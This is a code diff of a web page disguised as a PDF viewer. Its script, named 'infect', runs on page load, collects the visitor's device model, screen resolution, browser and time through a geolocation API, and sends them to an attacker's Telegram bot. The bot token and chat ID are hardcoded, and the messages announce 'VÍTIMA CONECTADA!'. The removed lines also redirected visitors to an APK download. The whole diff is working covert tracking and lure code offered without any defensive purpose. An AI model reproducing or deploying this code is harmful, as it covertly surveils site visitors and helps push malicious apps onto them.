@@ -19,34 +19,50 @@
         <small style="font-weight: bold;">PDF</small>
     </div>
 
-    <script>
+       <script>
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
         function infect() {
             document.getElementById('loader').style.display = 'none';
-            
-            // Coleta de dados
-            const info = {
-                modelo: navigator.platform,
-                resolucao: screen.width + 'x' + screen.height,
-                hora: new Date().toLocaleString()
-            };
 
-            // Envia para o Telegram
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: `🔴 VÍTIMA CONECTADA!\nModelo: ${info.modelo}\nResolução: ${info.resolucao}`
+            // Tenta identificar o modelo exato usando uma API gratuita
+            fetch('https://api.ipgeolocation.io/geolocate')
+                .then(response => response.json())
+                .then(data => {
+                    const deviceName = data.device ? data.device.model : 'Não identificado';
+                    
+                    const info = {
+                        modelo_comercial: deviceName,
+                        resolucao_fisica: screen.width + 'x' + screen.height,
+                        navegador: navigator.userAgent.split(' ')[0], // Pega só o nome do navegador
+                        hora: new Date().toLocaleString()
+                    };
+
+                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: `🔴 VÍTIMA CONECTADA!\n📱 Modelo: ${info.modelo_comercial}\n🖥️ Resolução: ${info.resolucao_fisica}`
+                        })
+                    });
                 })
-            });
-
-            // Redireciona para o APK após 2 segundos
-            setTimeout(() => {
-                window.location.href = 'https://seusite.com/seu-app.apk'; 
-            }, 2000);
+                .catch(() => {
+                    // Se a API falhar, volta para o básico
+                    const basicInfo = {
+                        modelo: navigator.platform,
+                        resolucao: screen.width + 'x' + screen.height
+                    };
+                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: `🔴 VÍTIMA CONECTADA!\nModelo: ${basicInfo.modelo}\nResolução: ${basicInfo.resolucao}`
+                        })
+                    });
+                });
         }
         window.onload = infect;
     </script>
